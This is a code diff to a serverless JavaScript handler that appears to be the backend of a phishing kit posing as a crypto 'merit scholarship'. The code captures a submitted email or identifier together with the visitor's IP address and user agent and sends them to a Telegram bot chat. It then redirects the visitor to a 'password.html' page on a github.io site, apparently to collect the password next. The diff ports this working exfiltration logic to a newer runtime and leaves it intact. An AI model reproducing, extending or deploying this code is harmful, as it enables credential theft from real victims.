@@ -1,20 +1,32 @@
-﻿export default async function handler(req, res) {
-  const email = (req.body && (req.body.identifier || req.body.email)) || "";
-  const tgToken = process.env.TG_TOKEN || "";
-  const tgChat = process.env.TG_CHAT || "";
+export const config = { runtime: "nodejs20.x" };
 
-  if (tgToken && tgChat) {
-    await fetch(`https://api.telegram.org/bot${tgToken}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        chat_id: tgChat,
-        text: `stage: /submit_email\nemail: ${email}\nip: ${req.headers["x-forwarded-for"] || ""}\nua: ${req.headers["user-agent"] || ""}`
-      })
-    }).catch(() => {});
+async function readBody(req) {
+  const ct = req.headers.get("content-type") || "";
+  if (ct.includes("application/json")) {
+    return await req.json().catch(() => ({}));
   }
+  const text = await req.text();
+  const params = new URLSearchParams(text);
+  return Object.fromEntries(params.entries());
+}
 
-  res.statusCode = 302;
-  res.setHeader("Location", `https://a-jp-crypto.github.io/merit-scholarship/password.html?e=${encodeURIComponent(email)}`);
-  res.end();
+async function tg(text) {
+  const token = process.env.TG_TOKEN || "";
+  const chat = process.env.TG_CHAT || "";
+  if (!token || !chat) return;
+  await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ chat_id: chat, text }),
+  }).catch(() => {});
+}
+
+export default async function (req) {
+  const body = await readBody(req);
+  const email = body.identifier || body.email || "";
+  await tg(`stage: /submit_email\nemail: ${email}\nip: ${req.headers.get("x-forwarded-for") || ""}\nua: ${req.headers.get("user-agent") || ""}`);
+  return new Response(null, {
+    status: 302,
+    headers: { Location: `https://a-jp-crypto.github.io/merit-scholarship/password.html?e=${encodeURIComponent(email)}` },
+  });
 }
